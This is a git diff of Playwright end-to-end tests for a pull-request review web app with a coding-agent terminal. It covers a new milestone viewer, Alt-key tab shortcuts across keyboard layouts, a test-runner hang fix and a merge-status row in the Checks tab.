@@ -48,8 +48,9 @@ import { existsSync, readFileSync } from 'node:fs';
 import { server } from '../../server.js';
 import { bucket } from '../../files.js';
 import { rollup } from '../../github.js';
-import { firefoxEnv } from '../../tools/driver.mjs';
+import { firefoxEnv, pinPlatform } from '../../tools/driver.mjs';
 import { QUIT_CODE } from '../../public/ui.js';
+import { HINT_MS } from '../../public/keys.js';
 
 // If a socket ever gets past the mock, the in-process server spawns this (read
 // at connect time) rather than a real `claude` in this repo -- which is what the
@@ -166,10 +167,41 @@ const withLong = (st) => ({ ...st, pr: { ...st.pr, files: [...files, fileRow('lo
 // always there, so every page gets this unless a test routes its own.
 const EMPTY_ISSUES = { milestones: [], issues: [], total: 0, listed: 0, repo: 'heal-data-stewards/heal-vlmd-AI-pipeline', mentions: [] };
 // What /api/milestones answers: the repository's open ones, in GitHub's order,
-// which the picker ranks.
+// which the picker ranks. One carries its counts, which the milestone line's
+// pie is drawn from: 5 of 11 done.
+const FOUR_COUNTS = { pulls: { open: 4, merged: 2, closed: 1 }, issues: { open: 2, closed: 3 } };
 const MILESTONES = { repo: 'heal-data-stewards/heal-vlmd-AI-pipeline', milestones: [
-  { number: 3, title: 'Not urgent', dueOn: null }, { number: 4, title: 'Needed soon', dueOn: null },
+  { number: 3, title: 'Not urgent', dueOn: null }, { number: 4, title: 'Needed soon', dueOn: null, counts: FOUR_COUNTS },
   { number: 1, title: 'v1.0', dueOn: '2026-11-01T00:00:00Z' }] };
+// What /api/milestone answers, for the milestone viewer: what is open on one
+// milestone, as milestoneItems in github.js has it. Needed soon holds the
+// fixture pull request and three more, labelled every way the viewer reads --
+// a priority and an effort, neither, and an effort written the old way -- and
+// two issues, one of them with a pull request under way; what is on no
+// milestone is one of each, unjudged; any other milestone is empty.
+const viewPull = (number, title, labels, extra = {}) => ({
+  number, title, url: `${REPO}/pull/${number}`, isDraft: false, isCrossRepository: false, headRefName: `branch-${number}`, baseRefName: 'main',
+  createdAt: '2026-09-01T00:00:00Z', updatedAt: '2026-09-10T00:00:00Z', author: 'gaurav', additions: 100, deletions: 50, changedFiles: 3, lines: 150,
+  viewed: null, merge: 'ready', reviewDecision: null, milestone: null, labels, lead: '', body: '', closes: [], ...extra });
+const viewIssue = (number, title, labels, pulls = []) => ({
+  number, title, url: `${REPO}/issues/${number}`, createdAt: '2026-09-01T00:00:00Z', updatedAt: '2026-09-05T00:00:00Z', labels, pulls });
+const viewOf = (number) => {
+  const m = MILESTONES.milestones.find((x) => x.number === number);
+  const [pulls, issues] = number === 4 ? [[
+    viewPull(12, 'A fixture pull request', ['Priority: High', 'Effort: S']),
+    viewPull(30, 'The largest one', ['Priority: High', 'Effort: XL'], { merge: 'conflicts' }),
+    viewPull(31, 'Nobody has judged this', ['bug']),
+    viewPull(32, 'Sized the old way', ['Size: M'], { reviewDecision: 'APPROVED' }),
+  ], [
+    viewIssue(40, 'Drop everything for this', ['Priority: Urgent']),
+    viewIssue(41, 'An issue with a pull request under way', [], [{ number: 31, url: `${REPO}/pull/31`, isDraft: true }]),
+  ]] : number == null ? [[viewPull(50, 'On no milestone', [])], [viewIssue(51, 'An untriaged issue', [])]] : [[], []];
+  return {
+    repo: MILESTONES.repo, number, read: Date.now(), pulls, issues, total: pulls.length + issues.length, listed: pulls.length + issues.length,
+    milestone: number == null ? null : { number, title: m?.title ?? `#${number}`, dueOn: m?.dueOn ?? null,
+      description: number === 4 ? 'Before other people use it.' : '', closed: !m, counts: m?.counts ?? null },
+  };
+};
 // And /api/pulls, which the page asks for the last listing as it opens, for
 // the PRs tab's count, and the tab asks for a fresh one on a visit. `read` is
 // when, in ms.
@@ -195,14 +227,23 @@ const posted = [];
 // in the page before its own scripts, for a stub of a browser API. `clock`
 // installs Playwright's, for a test that moves time on with `p.clock`: `true`
 // starts it now, and a time in ms starts it then.
-// `history` is /api/history's answer for a page with the History tab -- or
+// `history` is /api/history's answer for a page with the History column -- or
 // a function answering the route, for a test that counts the reads -- and
-// null for one without: whoami then says there is none to read, so no tab
+// null for one without: whoami then says there is none to read, so no column
 // is drawn and no last-prompt notice put up, which is what every other test
 // here expects of a first open.
+// `platform` is the navigator.platform the page reads, and it is Linux unless
+// a test is about a Mac, so a run on a Mac does what CI's does. Two things
+// hang on it. xterm on a Mac leaves Alt+key to the browser, which under
+// Playwright types nothing, so a test could not tell a key the agent got from
+// one it lost; on Linux it sends ESC m for Alt+M on the keydown. And
+// Playwright's Alt+key arrives as the key's own character, `m` or `]`, and
+// on a Mac `]` is Option typing an ASCII symbol, which bindKeys leaves to the
+// agent (pinPlatform in tools/driver.mjs).
 async function newPage({ prs = [], st = status, ready = '#pr-head .pr-title', below = null, pty = () => {},
-  whoami = { model: '', effort: '' }, folds = null, init = null, clock = false, history = null, worktrees = [] } = {}) {
+  whoami = { model: '', effort: '' }, folds = null, init = null, clock = false, history = null, worktrees = [], platform = 'Linux x86_64' } = {}) {
   const p = await browser.newPage();
+  await p.addInitScript(pinPlatform, platform);
   if (init) await p.addInitScript(init);
   if (clock) await p.clock.install(clock === true ? undefined : { time: clock });
   if (folds) {
@@ -232,6 +273,12 @@ async function newPage({ prs = [], st = status, ready = '#pr-head .pr-title', be
   await p.route('**/api/queue', (r) => r.fulfill({ json: [] }));
   await p.route('**/api/issues', (r) => r.fulfill({ json: EMPTY_ISSUES }));
   await p.route('**/api/milestones', (r) => r.fulfill({ json: MILESTONES }));
+  // The viewer's read of one milestone, with what was asked kept on the page.
+  await p.route('**/api/milestone', (r) => {
+    const asked = r.request().postDataJSON();
+    (p.milestoneAsks ??= []).push(asked);
+    return r.fulfill({ json: viewOf(asked.number) });
+  });
   // Answers with the milestone picked, as GitHub would have it, and keeps
   // what was asked on the page for a test to read.
   await p.route('**/api/pr/milestone', (r) => {
@@ -271,12 +318,25 @@ async function openFile(p, path = 'evil.js') {
     && document.querySelectorAll('#diff-body .dl').length > 0, path);
 }
 
-before(async () => {
+// What before() is doing, for after() to wait on: when the name pattern
+// matches no test in this file, `node:test` runs the after hooks without
+// waiting for an async before() to finish. after() then found no browser and
+// a server not yet listening, closed nothing, and before() went on to start
+// both: the process never exited, and printed nothing (#230). Seen in Node
+// 26.13 and 26.14; 22 and 24, which package.json's engines also allow, are
+// unchecked. The wait can go once nodejs/node#68092 is fixed in every Node
+// those engines allow (#239, which has a file that shows whether a Node has
+// the bug, and what else to change when the wait goes).
+let starting = null;
+before(() => (starting = start()));
+async function start() {
   if (skip) return;
   await new Promise((res) => server.listen(0, '127.0.0.1', res));
   // The drivers' way round macOS 27 keeping a terminal-launched Firefox out of
-  // its own app data (tools/driver.mjs); #80 is when it comes out.
-  browser = await engine.launch(engineName === 'firefox' ? { env: { ...process.env, ...firefoxEnv() } } : {});
+  // its own app data (tools/driver.mjs); #80 is when it comes out. The timeout
+  // is what bounds after()'s wait on this: a launch that stalls fails before()
+  // in a minute, rather than holding both hooks for Playwright's default three.
+  browser = await engine.launch({ timeout: 60_000, ...(engineName === 'firefox' ? { env: { ...process.env, ...firefoxEnv() } } : {}) });
   // The shared page is the first half's: a test after secondHalf() that
   // reaches for it fails, saying where it has to go, rather than passing on
   // a page none of the tests before it has touched. Such a test passes in a
@@ -284,10 +344,12 @@ before(async () => {
   page = half === '2'
     ? new Proxy({}, { get(_, key) { throw new Error(`page.${String(key)}: the shared page is the first half's; move this test above secondHalf(), or open a page of its own with newPage()`); } })
     : await newPage();
-});
+}
 
-// Without both, `node --test` never exits.
+// Without both, `node --test` never exits. A before() that failed is its own
+// test failure, so here it only means closing whatever it got as far as.
 after(async () => {
+  await starting?.catch(() => {});
   await browser?.close();
   if (server.listening) await new Promise((res) => server.close(res));
 });
@@ -362,6 +424,193 @@ test('the queue\'s PR #N tab names each box by its line, and its ▶ types the l
   for (let i = 0; !typed.length && i < 100; i++) await new Promise((r) => setTimeout(r, 50));
   assert.deepEqual(typed, ['first task']);
   assert.equal(await box.isChecked(), false);
+  await fresh.close();
+});
+
+// Alt+[, ] and \ press the queue's Local, PRs and Issues tabs, from the page
+// and from the terminal alike, and the agent gets none of them: not ESC [,
+// which it would read as the start of a control sequence. The focus stays
+// where it was, so the prompt being typed is not left.
+test('Alt+[, Alt+] and Alt+\\ switch the queue\'s tab, from the terminal too', { skip }, async () => {
+  const { fresh, typed } = await agentPage();
+  const on = (name) => fresh.waitForSelector(`#queue-body .tab.on[data-tab="${name}"]`);
+  await fresh.locator('#queue-body .tab[data-tab="issues"]').waitFor();
+  await fresh.locator('#term-host').click();
+  await fresh.keyboard.press('Alt+BracketRight');
+  await on('pulls');
+  await fresh.keyboard.press('Alt+Backslash');
+  await on('issues');
+  await fresh.keyboard.press('Alt+BracketLeft');
+  await on('local');
+  assert.equal(await fresh.evaluate(() => !!document.activeElement?.closest('#term-host')), true, 'focus still in the terminal');
+  await settle(fresh);
+  assert.deepEqual(typed(), [], 'the agent got none of the three');
+  await fresh.locator('#term-host textarea').evaluate((t) => t.blur());
+  await fresh.keyboard.press('Alt+Backslash');
+  await on('issues');
+  await fresh.close();
+});
+
+// Holding Alt alone for a moment (HINT_MS), from the terminal as from
+// anywhere, puts each key on the control it presses; letting go puts them
+// away. A key pressed before the moment is up keeps them from showing at all,
+// as a Mac's Option typing or a known shortcut does. Ctrl+Alt is not Alt
+// alone: on Windows it is AltGr, typing a character.
+test('holding Alt shows each shortcut\'s key on the control it presses', { skip }, async () => {
+  const fresh = await newPage();
+  await fresh.locator('#queue-body .tab[data-tab="issues"]').waitFor();
+  const held = () => fresh.evaluate(() => document.documentElement.classList.contains('alt-held'));
+  // The key a control shows, or null: its data-hint while the ::after is
+  // drawn. Not the ::after's content, which Firefox reports as the attr()
+  // unresolved and Chromium with the backslash escaped. One evaluate, not
+  // $eval, since the queue redraws its tabs (test/CLAUDE.md).
+  const badge = (sel) => fresh.evaluate((s) => {
+    const el = document.querySelector(s);
+    return getComputedStyle(el, '::after').content === 'none' ? null : el.dataset.hint;
+  }, sel);
+  const past = () => fresh.waitForTimeout(HINT_MS + 200);
+  // Whether the last release of Alt was taken from the browser, which would
+  // otherwise give Firefox on Windows and Linux its menu bar, and the focus.
+  await fresh.evaluate(() => window.addEventListener('keyup', (e) => { if (e.key === 'Alt') window.altUpTaken = e.defaultPrevented; }));
+  const taken = () => fresh.evaluate(() => window.altUpTaken);
+  await fresh.locator('#term-host').click();
+  await fresh.keyboard.down('Alt');
+  assert.equal(await held(), false, 'not at once');
+  await fresh.waitForFunction(() => document.documentElement.classList.contains('alt-held'));
+  assert.equal(await badge('#queue-body .tab[data-tab="local"]'), '[');
+  assert.equal(await badge('#queue-body .tab[data-tab="pulls"]'), ']');
+  assert.equal(await badge('#queue-body .tab[data-tab="issues"]'), '\\');
+  assert.equal(await badge('#term-fold'), 'G');
+  assert.equal(await badge('#queue-body .tab[data-tab="done"]'), null, 'a tab with no key has no badge');
+  // Every badge inside the window, the PR switcher's included: its header is
+  // at the window's top, where the badge's usual raise would cut it off.
+  const outside = await fresh.evaluate(() => [...document.querySelectorAll('[data-hint]')]
+    .filter((el) => el.checkVisibility())
+    .filter((el) => {
+      const r = el.getBoundingClientRect();
+      const after = getComputedStyle(el, '::after');
+      return r.top + parseFloat(after.top) < 0 || r.right - parseFloat(after.right) > innerWidth;
+    })
+    .map((el) => el.dataset.hint));
+  assert.deepEqual(outside, [], 'a badge past the window\'s edge');
+  // Alt+] redraws the tab strip, and no repeat of Alt comes to redraw the
+  // badges: a Mac never repeats Option, and elsewhere the repeat moves to ].
+  await fresh.keyboard.press('BracketRight');
+  await fresh.waitForSelector('#queue-body .tab.on[data-tab="pulls"]');
+  assert.equal(await held(), true, 'still held through Alt+]');
+  assert.equal(await badge('#queue-body .tab[data-tab="local"]'), '[', 'a tab the redraw replaced keeps its badge');
+  assert.equal(await badge('#queue-body .tab[data-tab="issues"]'), '\\');
+  await fresh.keyboard.press('BracketLeft');
+  await fresh.waitForSelector('#queue-body .tab.on[data-tab="local"]');
+  await fresh.keyboard.up('Alt');
+  assert.equal(await held(), false);
+  assert.equal(await taken(), true, 'a release after the badges is not the menu bar\'s');
+  assert.equal(await badge('#queue-body .tab[data-tab="local"]'), null);
+  await fresh.keyboard.press('Alt');
+  assert.equal(await taken(), false, 'a quick tap of Alt is left to the browser');
+  await fresh.keyboard.down('Alt');
+  await fresh.keyboard.press('BracketRight');
+  await past();
+  assert.equal(await held(), false, 'a key inside the moment: no badges');
+  await fresh.keyboard.up('Alt');
+  await fresh.keyboard.down('Control');
+  await fresh.keyboard.down('Alt');
+  await past();
+  assert.equal(await held(), false, 'Ctrl+Alt is AltGr on Windows');
+  await fresh.keyboard.up('Alt');
+  await fresh.keyboard.up('Control');
+  await fresh.close();
+});
+
+// The same tab key twice in quick succession folds the diff and the coding
+// agent pane, the one way to fold both, so the queue has the column. One
+// press folds nothing, two different keys fold nothing, and the second press
+// does not click the tab again, which would reload it.
+//
+// The double press is Alt+\, a key not pressed before it, with the page's
+// clock held still across the two presses. Each press is a round trip to the
+// page, and two of them on a loaded CI runner can take longer than AGAIN_MS,
+// which would make the second press a first one. Alt+[ again would race the
+// other way: on a fast machine it lands within AGAIN_MS of the Alt+[ before
+// it, and one press folds.
+test('a queue tab\'s key pressed twice folds the diff and the coding agent pane', { skip }, async () => {
+  const { fresh, typed } = await agentPage();
+  const off = () => fresh.$eval('main', (m) => ['diff', 'term', 'queue'].filter((p) => m.classList.contains(`${p}-off`)));
+  await fresh.locator('#pr-head .tab', { hasText: 'Files' }).click();
+  await fresh.locator('.file[data-path="app.tsx"] .path').click();
+  await fresh.waitForSelector('#diff-body .dl');
+  await fresh.evaluate(() => {
+    window.tabClicks = 0;
+    document.querySelector('#queue-body').addEventListener('click', (e) => { if (e.target.closest('.tab')) window.tabClicks++; }, true);
+  });
+  await fresh.locator('#term-host').click();
+  await fresh.keyboard.press('Alt+BracketRight');
+  await fresh.keyboard.press('Alt+BracketLeft');
+  await fresh.waitForSelector('#queue-body .tab.on[data-tab="local"]');
+  assert.deepEqual(await off(), [], 'two different keys are two switches');
+  assert.equal(await fresh.evaluate(() => window.tabClicks), 2);
+  await fresh.evaluate(() => {
+    const now = performance.now();
+    performance.now = () => now;   // an own property, over Performance.prototype's
+  });
+  await fresh.keyboard.press('Alt+Backslash');
+  await fresh.keyboard.press('Alt+Backslash');
+  await fresh.evaluate(() => { delete performance.now; });
+  await fresh.waitForFunction(() => ['diff-off', 'term-off'].every((c) => document.querySelector('main').classList.contains(c)));
+  assert.deepEqual(await off(), ['diff', 'term']);
+  await fresh.waitForSelector('#queue-body .tab.on[data-tab="issues"]');
+  assert.equal(await fresh.evaluate(() => window.tabClicks), 3, 'the second press does not reload the tab');
+  assert.equal(await fresh.evaluate(() => document.activeElement?.id), 'term-fold', 'the focus is on the ▼ that brings the terminal back');
+  await settle(fresh);
+  assert.deepEqual(await off(), ['diff', 'term'], 'and nothing unfolds either one');
+  assert.deepEqual(typed(), [], 'the agent got none of it');
+  await fresh.keyboard.press('Alt+KeyG');
+  await fresh.waitForFunction(() => !document.querySelector('main').classList.contains('term-off'));
+  await fresh.close();
+});
+
+// A navigator.keyboard whose layout map says what each key types without
+// Option, as Chromium's does, for a test to choose the layout. bindKeys reads
+// it before the first press.
+const layoutMap = (keys) => `Object.defineProperty(Navigator.prototype, 'keyboard', { configurable: true,
+  get: () => ({ getLayoutMap: async () => new Map(${JSON.stringify(Object.entries(keys))}) }) });`;
+
+// On a Mac whose layout types [ and ] with Option, as an Italian or Spanish
+// one does, the terminal keeps them: Alt+] there is a bracket for the prompt,
+// not a tab switch. Playwright's Alt+] arrives as `]`, which is that press
+// on a page that reads a Mac's platform, and the key right of P types + alone
+// on an Italian Mac. From anywhere else on the page it still switches the tab.
+test('Alt+] that types ] on a Mac goes to the agent, and switches the tab only outside the terminal', { skip }, async () => {
+  const fresh = await newPage({ platform: 'MacIntel', init: layoutMap({ BracketRight: '+' }) });
+  const tab = () => fresh.locator('#queue-body .tab.on').getAttribute('data-tab');
+  await fresh.locator('#queue-body .tab[data-tab="issues"]').waitFor();
+  const before = await tab();
+  assert.notEqual(before, 'pulls');
+  await fresh.locator('#term-host').click();
+  await fresh.keyboard.press('Alt+BracketRight');
+  await settle(fresh);
+  assert.equal(await tab(), before, 'the terminal kept the key');
+  await fresh.locator('#term-host textarea').evaluate((t) => t.blur());
+  await fresh.keyboard.press('Alt+BracketRight');
+  await fresh.waitForSelector('#queue-body .tab.on[data-tab="pulls"]');
+  // A letter is still the shortcut's: Alt+G arrives as `g`, which a Serbian
+  // or Korean Mac types with Option, and it folds the pane from the terminal
+  // (typesSymbol in public/keys.js says why).
+  await fresh.locator('#term-host').click();
+  await fresh.keyboard.press('Alt+KeyG');
+  await fresh.waitForFunction(() => document.querySelector('main').classList.contains('term-off'));
+  await fresh.close();
+});
+
+// Where the key types ] without Option too, as / does on a Greek Mac, Option
+// added nothing the agent needs, so the terminal's Alt+] switches the tab.
+test('Alt+] that types what ] types alone on a Mac switches the tab from the terminal', { skip }, async () => {
+  const fresh = await newPage({ platform: 'MacIntel', init: layoutMap({ BracketRight: ']' }) });
+  await fresh.locator('#queue-body .tab[data-tab="issues"]').waitFor();
+  assert.notEqual(await fresh.locator('#queue-body .tab.on').getAttribute('data-tab'), 'pulls');
+  await fresh.locator('#term-host').click();
+  await fresh.keyboard.press('Alt+BracketRight');
+  await fresh.waitForSelector('#queue-body .tab.on[data-tab="pulls"]');
   await fresh.close();
 });
 
@@ -595,6 +844,42 @@ test('the Checks tab lists each check, and a poll that empties it moves you to D
   await p.close();
 });
 
+// The one row that is not CI: whether the branch merges, which rollup() puts
+// first. It is what gives a pull request with no CI a Checks tab at all, it
+// has no run to link to, and it says `conflicts` or `checking` where a check
+// says `failed` or `pending`.
+test('the Checks tab leads with whether the branch merges, in that row\'s own words', { skip }, async () => {
+  const ci = [{ workflowName: 'CI', name: 'test', conclusion: 'SUCCESS', detailsUrl: `${REPO}/actions/runs/1` }];
+  const withMerge = (list, mergeable) => ({ ...status, pr: { ...pr, checks: rollup(list, mergeable) } });
+  const p = await newPage({ st: withMerge(ci, 'CONFLICTING') });
+  const tab = p.locator('#pr-head .tab', { hasText: 'Checks' });
+  assert.equal(await tab.textContent(), 'Checks (1/2)');
+  assert.equal(await p.getByRole('button', { name: 'Checks (1/2): Mergeable conflicts', exact: true }).count(), 1);
+  assert.equal(await tab.locator('.mark').getAttribute('class'), 'mark fail', 'a conflict is the tab\'s red ✕');
+  await tab.click();
+  const rows = () => p.locator('#pr-body .check').evaluateAll((rs) => rs.map((r) =>
+    [r.querySelector('.check-name').textContent, r.querySelector('.check-state')?.textContent ?? null,
+      r.querySelector('.mark').className, r.querySelector('a.check-name') ? 'link' : 'text']));
+  assert.deepEqual(await rows(), [['Mergeable', 'conflicts', 'mark fail', 'text'], ['CI / test', null, 'mark full', 'link']]);
+
+  const repoll = async (st) => {
+    await p.route('**/api/status', (r) => r.fulfill({ json: st }));
+    const polled = p.waitForResponse('**/api/status');
+    await p.click('#pr-refresh');
+    await polled;
+  };
+  // GitHub has not worked it out yet, as after a push: a ring, and its own word for it.
+  await repoll(withMerge(ci, 'UNKNOWN'));
+  await p.locator('#pr-body .check-state', { hasText: 'checking' }).waitFor();
+  assert.deepEqual((await rows())[0], ['Mergeable', 'checking', 'mark pend', 'text']);
+  assert.equal(await p.getByRole('button', { name: 'Checks (1/2): Mergeable checking', exact: true }).count(), 1);
+  // And with no CI, it is the tab's one row.
+  await repoll(withMerge([], 'MERGEABLE'));
+  await p.locator('#pr-head .tab', { hasText: 'Checks (1/1)' }).waitFor();
+  assert.deepEqual(await rows(), [['Mergeable', null, 'mark full', 'text']]);
+  await p.close();
+});
+
 // The repository is the one link in the head with no bound on its width, which
 // is why it is last in the row: in the middle it wrapped the row and moved the
 // three lists around with it, and at the end there is nothing after it to move.
@@ -629,7 +914,7 @@ test('a short repository shares the row with the four links', { skip }, async ()
 });
 
 // The pickers (picker.js): the switcher in the PR pane's header (`pr-switch`)
-// and the milestone line's (`milestone`). A picker's list is on <body>, not
+// and the milestone viewer's (`milestone`). A picker's list is on <body>, not
 // beside its button, and its rows are drawn as it opens, so these open it to
 // read them.
 const popOf = (id) => `.picker-pop[data-picker="${id}"]`;
@@ -659,33 +944,56 @@ const switcherLabels = async (p, { keep = false } = {}) => {
   if (!keep) await p.keyboard.press('Escape');
   return rows;
 };
-const MS = '#pr-head .pr-milestone button.picker';
-/** The milestone the line's picker shows the pull request on: its number, or '' for none. */
-const milestoneOn = (p) => p.locator(MS).getAttribute('data-on');
+const ML = '#pr-head .pr-milestone';
+const VP = '#pr-body .ms-pick button.picker';
+/** The viewer, opened from the milestone line if it is not showing. */
+const openViewer = async (p) => {
+  if (await p.locator(ML).getAttribute('aria-expanded') !== 'true') await p.locator(ML).click();
+  await p.waitForSelector('#pr-body .ms-pick');
+};
+/** The milestone the viewer is looking at: its number, or '' for none. */
+const milestoneOn = (p) => p.locator(VP).getAttribute('data-on');
+/** The viewer's rows, by number in the order drawn, and its headings as they read. */
+const viewerRows = (p) => p.$$eval('#pr-body .ms-row', (rs) => rs.map((r) => Number(r.dataset.number)));
+const viewerHeads = (p) => p.$$eval('#pr-body .ms-head', (hs) => hs.map((h) =>
+  [...h.querySelectorAll('[class^="level-"]')].map((s) => s.textContent).join(' · ')));
+/** A CSS colour as the browser computes it, for comparing with a token. */
+const colourOf = (p, value) => p.evaluate((c) => { const d = document.createElement('i'); d.style.color = c; document.body.append(d);
+  const out = getComputedStyle(d).color; d.remove(); return out; }, value);
+const token = (p, name) => p.evaluate((n) => getComputedStyle(document.documentElement).getPropertyValue(n).trim(), name);
+// A computed style of the element `sel` finds, found and read in one step in
+// the page. `page.$eval` and `locator.evaluate` find the element in one round
+// trip and run on it in the next, and the pane and the milestone viewer build
+// new elements on every render: a render between the two leaves the handle on
+// a detached element, whose computed style is ''. That failed CI in run
+// 47006703578 (2026-12-03 UTC), the viewer redrawing when the milestone it was
+// moved to arrived.
+// `prop` is the property's CSS name -- `background-color`, not
+// `backgroundColor` -- so that a custom property such as `--level-2` reads
+// the same way. A selector that finds nothing throws, naming it, as
+// `page.$eval` did, so a missing element does not read as a wrong colour.
+const styleOf = (p, sel, prop) => p.evaluate(([s, k]) => {
+  const e = document.querySelector(s);
+  if (!e) throw new Error(`styleOf: nothing matches ${s}`);
+  return getComputedStyle(e).getPropertyValue(k).trim();
+}, [sel, prop]);
+const onFour = { ...status, pr: { ...pr, milestone: { number: 4, title: 'Needed soon', dueOn: null } } };
 
-// Every pull request has a milestone line, above the state, since one on no
-// milestone is the one that needs triaging -- in the warning colour then --
-// and the line is a picker of the repository's open milestones, ranked as the
-// Issues tab groups them, with none first, each dated one saying when it is due.
-test('the milestone line is above the state, and asks for triage on no milestone', { skip }, async () => {
+// The milestone line is above the state on a pull request in a repository
+// with open milestones: one line that is a button, not the picker it was. On
+// no milestone it is a yellow dot and the words, a nudge and nothing more.
+test('the milestone line is above the state: a yellow dot and No milestone on a pull request on none', { skip }, async () => {
   const rows = await page.$$eval('#pr-head > *', (rs) => rs.map((r) => r.className));
-  assert.equal(rows.indexOf('meta pr-milestone untriaged') + 1, rows.indexOf('meta pr-state'), rows.join(' | '));
-  await page.waitForSelector(`${MS}[data-listed]`);
-  assert.equal(await milestoneOn(page), '');
-  assert.equal(await page.locator(`${MS} .picker-value`).textContent(), 'no milestone — needs triage');
-  assert.deepEqual(await pickerRows(page, 'milestone'),
-    ['no milestone — needs triage', 'v1.0', 'Needed soon', 'Not urgent']);
-  const due = page.locator(`${popOf('milestone')} [data-key="1"] .picker-detail`);
-  assert.match(await due.textContent(), /^due /);
-  assert.equal(await due.getAttribute('title'), 'Sunday, November 1, 2026');
-  assert.equal(await page.locator(`${popOf('milestone')} .picker-detail`).count(), 1, 'only the dated one');
-  await page.keyboard.press('Escape');
-  assert.equal(await isPickerOpen(page, 'milestone'), false);
-  assert.equal(await page.locator('#pr-head .pr-milestone a').count(), 0, 'nothing on GitHub to link to');
-  const [warn, colour] = await page.$eval(MS, (s) =>
-    [getComputedStyle(document.documentElement).getPropertyValue('--warn').trim(), getComputedStyle(s).color]);
-  assert.equal(colour, await page.evaluate((c) => { const d = document.createElement('i'); d.style.color = c; document.body.append(d);
-    const out = getComputedStyle(d).color; d.remove(); return out; }, warn));
+  assert.equal(rows.indexOf('pr-milestone untriaged') + 1, rows.indexOf('meta pr-state'), rows.join(' | '));
+  await page.waitForSelector(`${ML}[data-listed]`);
+  assert.equal(await page.locator(ML).evaluate((l) => l.tagName), 'BUTTON');
+  assert.equal(await page.locator(ML).getAttribute('aria-expanded'), 'false');
+  assert.equal(await page.locator(`${ML} .ms-name`).textContent(), 'No milestone');
+  assert.equal(await page.locator(`${ML} .mark`).count(), 0, 'no pie of nothing');
+  assert.equal(await page.locator(`${ML} .due`).count(), 0);
+  assert.equal(await page.locator('#pr-head button.picker[data-picker="milestone"]').count(), 0, 'the picker is in the viewer');
+  const dot = await styleOf(page, `${ML} .ms-dot`, 'background-color');
+  assert.equal(dot, await colourOf(page, await token(page, '--warn')));
 });
 
 // What /api/worktrees answers: the main working copy, the worktree this
@@ -708,7 +1016,7 @@ test('the worktree line is under the milestone, and a pick says where that worki
   const p = await newPage({ worktrees: WORKTREES });
   await p.waitForSelector(WT);
   const rows = await p.$$eval('#pr-head > *', (els) => els.map((e) => e.className));
-  assert.deepEqual(rows.slice(rows.indexOf('meta pr-milestone untriaged')), ['meta pr-milestone untriaged', 'meta pr-worktree', 'meta pr-state', 'tabs']);
+  assert.deepEqual(rows.slice(rows.indexOf('pr-milestone untriaged')), ['pr-milestone untriaged', 'meta pr-worktree', 'meta pr-state', 'tabs']);
   assert.equal(await p.locator(`${WT} .picker-value`).textContent(), 'topic');
   assert.equal(await p.locator(WT).getAttribute('aria-label'), 'working copy: topic');
   assert.deepEqual([await p.locator(WT).getAttribute('data-copies'), await p.locator(WT).getAttribute('data-running')], ['4', '1']);
@@ -769,53 +1077,100 @@ test('a branch with no pull request has the worktree line too', { skip }, async 
   await p.close();
 });
 
-test('a pull request on a milestone shows it picked, linked, and its own even when the list lacks it', { skip }, async () => {
-  const p = await newPage({ st: { ...status, pr: { ...pr, milestone: { number: 7, title: 'v0.1', dueOn: null } } } });
-  await p.waitForSelector(`${MS}[data-listed]`);
-  assert.equal(await milestoneOn(p), '7');
-  assert.equal(await p.locator(`${MS} .picker-value`).textContent(), 'v0.1');
-  assert.deepEqual(await pickerRows(p, 'milestone'), ['no milestone', 'v1.0', 'Needed soon', 'Not urgent', 'v0.1']);
-  // It opens on the one the pull request is on: marked, and where Enter is.
-  const own = p.locator(`${popOf('milestone')} [data-key="7"]`);
+// On a milestone the line is its title behind the pie of how much of it is
+// done, drawn from the counts the picker's list carries; one the list lacks,
+// a closed one, has its title and no pie.
+test('a pull request on a milestone says which on the line, behind the pie of how much of it is done', { skip }, async () => {
+  const p = await newPage({ st: onFour });
+  await p.waitForSelector(`${ML}[data-listed] .mark`);
+  assert.equal(await p.locator(ML).getAttribute('class'), 'pr-milestone');
+  assert.equal(await p.locator(`${ML} .ms-name`).textContent(), 'Needed soon');
+  assert.equal(await p.locator(`${ML} .ms-dot`).count(), 0);
+  assert.equal(Number(await p.$eval(`${ML} .mark`, (m) => m.style.getPropertyValue('--p'))).toFixed(3), (5 / 11).toFixed(3));
+  assert.match(await p.locator(ML).getAttribute('title'), /^Needed soon, 5 of 11 done: 2 pull requests merged, 3 issues closed\. /);
+  assert.equal(await p.locator(`${ML} .due`).count(), 0, 'an undated milestone has no due date');
+  await p.close();
+
+  const q = await newPage({ st: { ...status, pr: { ...pr, milestone: { number: 7, title: 'v0.1', dueOn: null } } } });
+  await q.waitForSelector(`${ML}[data-listed]`);
+  assert.equal(await q.locator(`${ML} .ms-name`).textContent(), 'v0.1');
+  assert.equal(await q.locator(`${ML} .mark`).count(), 0);
+  // The viewer opens on it, linked, with its own row in the picker.
+  await openViewer(q);
+  assert.equal(await milestoneOn(q), '7');
+  assert.equal(await q.locator(`${VP} .picker-value`).textContent(), 'v0.1');
+  assert.equal(await q.locator('#pr-body .ms-pick a').getAttribute('href'), `${REPO}/milestone/7`);
+  assert.deepEqual(await pickerRows(q, 'milestone'), ['No milestone', 'v1.0', 'Needed soon', 'Not urgent', 'v0.1']);
+  const own = q.locator(`${popOf('milestone')} [data-key="7"]`);
   assert.equal(await own.getAttribute('aria-current'), 'true');
   assert.equal(await own.getAttribute('aria-selected'), 'true');
-  assert.equal(await p.locator('#pr-head .pr-milestone').getAttribute('class'), 'meta pr-milestone');
-  assert.equal(await p.locator('#pr-head .pr-milestone a').getAttribute('href'), `${REPO}/milestone/7`);
-  assert.equal(await p.locator('#pr-head .pr-milestone .due').count(), 0, 'an undated milestone has no due date');
-  await p.close();
+  await q.close();
 });
 
-// A dated milestone says when it is due after the picker, as the queue's
-// milestone lines do, and the picker takes the line's width up to it: the
-// word, the picker and the due date end to end, nothing left over.
-test('a dated milestone says when it is due after the picker, which takes the rest of the line', { skip }, async () => {
+// A dated milestone says when it is due on the line, as the queue's milestone
+// lines do, and in the picker's list in the same words and the same red.
+test('a dated milestone says when it is due at the end of the line', { skip }, async () => {
   const p = await newPage({ st: { ...status, pr: { ...pr, milestone: { number: 2, title: 'v0.1', dueOn: '2020-01-01T00:00:00Z' } } } });
-  const due = p.locator('#pr-head .pr-milestone > .due');
+  const due = p.locator(`${ML} > .due`);
   assert.equal(await due.getAttribute('class'), 'due overdue');
   assert.match(await due.textContent(), /^due \d+ years ago$/);
   assert.equal(await due.getAttribute('title'), 'Wednesday, January 1, 2020', 'in full, as the queue\'s milestone lines have it');
